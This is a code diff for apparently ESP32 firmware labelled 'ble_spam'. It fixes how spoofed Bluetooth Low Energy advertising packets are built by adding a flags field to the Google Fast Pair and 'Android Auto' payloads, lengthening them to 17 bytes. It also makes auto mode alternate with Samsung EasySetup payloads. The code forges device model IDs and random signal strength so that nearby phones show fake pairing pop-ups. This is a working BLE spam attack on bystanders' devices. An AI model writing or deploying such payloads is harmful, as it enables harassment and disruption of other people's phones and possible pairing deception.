@@ -924,22 +924,25 @@ static int build_fastpair_list(const fastpair_model_t *models, int count,
 {
     const fastpair_model_t *m = &models[esp_random() % (uint32_t)count];
     uint32_t model = m->model;
-    out[0] = 3;
-    out[1] = 0x03;
-    out[2] = 0x2c;
-    out[3] = 0xfe;
-    out[4] = 6;
-    out[5] = 0x16;
-    out[6] = 0x2c;
-    out[7] = 0xfe;
-    out[8] = (uint8_t)((model >> 16) & 0xff);
-    out[9] = (uint8_t)((model >> 8) & 0xff);
-    out[10] = (uint8_t)(model & 0xff);
-    out[11] = 2;
-    out[12] = 0x0a;
-    out[13] = (uint8_t)((int)(esp_random() % 121) - 100);
+    out[0] = 2;
+    out[1] = 0x01;
+    out[2] = 0x06;
+    out[3] = 3;
+    out[4] = 0x03;
+    out[5] = 0x2c;
+    out[6] = 0xfe;
+    out[7] = 6;
+    out[8] = 0x16;
+    out[9] = 0x2c;
+    out[10] = 0xfe;
+    out[11] = (uint8_t)((model >> 16) & 0xff);
+    out[12] = (uint8_t)((model >> 8) & 0xff);
+    out[13] = (uint8_t)(model & 0xff);
+    out[14] = 2;
+    out[15] = 0x0a;
+    out[16] = (uint8_t)((int)(esp_random() % 121) - 100);
     snprintf(name, name_len, "%s", m->name);
-    return 14;
+    return 17;
 }
 
 static int build_fastpair_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t name_len)
@@ -954,22 +957,25 @@ static int build_android_auto_payload(uint8_t *out, char *name, size_t name_len)
 {
     const bool second = (esp_random() & 1) != 0;
     const uint32_t model = second ? 0x070000 : 0x000007;
-    out[0] = 3;
-    out[1] = 0x03;
-    out[2] = 0x2c;
-    out[3] = 0xfe;
-    out[4] = 6;
-    out[5] = 0x16;
-    out[6] = 0x2c;
-    out[7] = 0xfe;
-    out[8] = (uint8_t)((model >> 16) & 0xff);
-    out[9] = (uint8_t)((model >> 8) & 0xff);
-    out[10] = (uint8_t)(model & 0xff);
-    out[11] = 2;
-    out[12] = 0x0a;
-    out[13] = (uint8_t)((int)(esp_random() % 121) - 100);
+    out[0] = 2;
+    out[1] = 0x01;
+    out[2] = 0x06;
+    out[3] = 3;
+    out[4] = 0x03;
+    out[5] = 0x2c;
+    out[6] = 0xfe;
+    out[7] = 6;
+    out[8] = 0x16;
+    out[9] = 0x2c;
+    out[10] = 0xfe;
+    out[11] = (uint8_t)((model >> 16) & 0xff);
+    out[12] = (uint8_t)((model >> 8) & 0xff);
+    out[13] = (uint8_t)(model & 0xff);
+    out[14] = 2;
+    out[15] = 0x0a;
+    out[16] = (uint8_t)((int)(esp_random() % 121) - 100);
     snprintf(name, name_len, "%s", second ? "Android Auto 2" : "Android Auto");
-    return 14;
+    return 17;
 }
 
 static int build_samsung_easysetup(uint8_t *out, char *name, size_t name_len, uint32_t pos)
@@ -1032,6 +1038,9 @@ static int build_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t 
         return build_fastpair_payload(BLE_MODE_ANDROID, out, name, name_len);
     }
     if (mode == BLE_MODE_AUTO) {
+        if ((s_auto_pos++ & 1) == 0) {
+            return build_samsung_easysetup(out, name, name_len, s_ss_pos++);
+        }
         return build_android_auto_payload(out, name, name_len);
     }
     if (mode == BLE_MODE_GOOGLE) {
